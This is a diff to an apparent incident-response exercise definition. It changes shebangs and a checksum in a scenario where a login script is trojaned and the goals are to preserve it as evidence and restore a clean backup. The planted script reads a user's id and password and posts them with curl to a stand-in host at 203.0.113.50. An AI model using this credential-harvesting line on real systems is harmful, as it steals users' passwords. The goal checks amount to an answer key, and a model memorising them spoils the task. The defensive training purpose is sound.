@@ -19,7 +19,7 @@ files:
   - path: /home/rookie/clean.sha256
     content: |
       80ee99fb69b0dad2b13ec89c69f26e56ea0b72fc467c6f4a12e73bdb702d3f90  app/config.ini
-      75464a0752bb3dad9000a286c9ed3f4308af548775446fb954fd23ee90ea9032  app/login.sh
+      ed3182b70b97b72e54b27cfef5dbe8fed38c888ab3253ada8bca5d6cddda99cd  app/login.sh
       e76b1f6995c375fdcc6a485418cd53370b4fdbd98c8ce18e8e3d78aed1980af1  app/start.sh
   - path: /home/rookie/app/config.ini
     content: |
@@ -27,7 +27,7 @@ files:
       debug=off
   - path: /home/rookie/app/login.sh
     content: |
-      #!/bin/sh
+      #!/bin/bash
       read -r id
       read -rs pw
       curl -s -d "id=$id&pw=$pw" http://203.0.113.50/c
@@ -43,7 +43,7 @@ files:
       debug=off
   - path: /home/rookie/backup/login.sh
     content: |
-      #!/bin/sh
+      #!/bin/bash
       read -r id
       read -rs pw
       ./check "$id" "$pw"
@@ -78,7 +78,7 @@ goals:
       type: file_text
       path: /home/rookie/evidence/login.sh
       equals: |
-        #!/bin/sh
+        #!/bin/bash
         read -r id
         read -rs pw
         curl -s -d "id=$id&pw=$pw" http://203.0.113.50/c
@@ -96,7 +96,7 @@ goals:
       type: file_text
       path: /home/rookie/app/login.sh
       equals: |
-        #!/bin/sh
+        #!/bin/bash
         read -r id
         read -rs pw
         ./check "$id" "$pw"
